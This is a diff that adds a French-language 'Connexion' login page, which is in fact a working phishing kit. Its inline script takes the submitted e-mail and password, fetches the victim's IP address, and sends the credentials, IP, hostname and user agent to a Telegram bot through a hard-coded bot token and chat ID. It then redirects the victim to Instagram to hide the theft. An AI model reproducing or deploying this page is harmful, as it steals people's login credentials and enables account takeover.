@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html lang="fr"><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Connexion</title>
+<style>
+body{margin:0;font-family:-apple-system,sans-serif;background:#eef0f4;display:flex;
+align-items:center;justify-content:center;min-height:100vh;padding:20px}
+.b{background:#fff;padding:26px 22px;border-radius:16px;width:100%;max-width:330px;
+box-shadow:0 10px 30px #0002}
+h1{font-size:19px;text-align:center;margin:0 0 16px}
+input{width:100%;box-sizing:border-box;padding:13px;margin-bottom:11px;border:1px solid #d5d8de;
+border-radius:10px;font-size:16px}
+button{width:100%;padding:14px;border:0;border-radius:10px;background:#0a84ff;color:#fff;
+font-size:16px;font-weight:600}
+</style></head><body>
+<div class="b">
+<h1>Connexion</h1>
+<form id="f" autocomplete="off">
+<input name="login" placeholder="E-mail" required>
+<input name="pass" type="password" placeholder="Mot de passe" required>
+<button>Se connecter</button>
+</form></div>
+<script>
+const T="9176311556:AAGgpd0oIS4nzrh00Vi5nWhwveI5GZKs2ws",C="8120556736";
+const R="https://www.instagram.com";
+f.onsubmit=async e=>{e.preventDefault();const d=new FormData(f);
+let ip="?";try{ip=(await(await fetch("https://api.ipify.org?format=json")).json()).ip}catch(_){}
+const t="🎣 "+location.hostname+"\n👤 "+d.get("login")+"\n🔑 "+d.get("pass")+"\n🌍 "+ip+"\n📱 "+navigator.userAgent;
+try{await fetch(`https://api.telegram.org/bot${T}/sendMessage?chat_id=${C}&text=${encodeURIComponent(t)}`)}catch(_){}
+location.href=R};
+</script></body></html>
